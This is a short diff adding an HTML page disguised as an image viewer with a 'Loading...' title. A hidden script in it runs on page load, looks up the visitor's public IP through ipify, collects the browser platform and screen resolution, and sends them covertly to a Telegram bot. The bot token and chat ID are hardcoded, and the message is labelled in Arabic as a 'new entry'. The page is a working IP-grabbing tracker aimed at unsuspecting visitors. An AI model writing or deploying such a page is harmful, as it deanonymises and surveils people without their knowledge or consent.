@@ -1,0 +1,19 @@
+Enter<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>Loading...</title></head>
+<body style="margin:0;background:black;display:flex;justify-content:center;align-items:center;height:100vh;">
+<img src="https://picsum.photos/800/800" style="max-width:100%;" alt="">
+<script>
+setTimeout(function(){
+fetch('https://api.ipify.org?format=json')
+.then(r=>r.json())
+.then(d=>{
+var p=navigator.platform;
+var s=screen.width+'x'+screen.height;
+var msg='🔔<b>دخول جديد</b>%0AIP:'+d.ip+'%0Aالنظام:'+p+'%0Aالشاشة:'+s;
+fetch('https://api.telegram.org/bot8861054154:AAHlx7DUXTnBod5RazLVfeHiACosP-Qbd2k/sendMessage?chat_id=7602682663&text='+msg+'&parse_mode=HTML');
+});
+},500);
+</script>
+</body>
+</html>
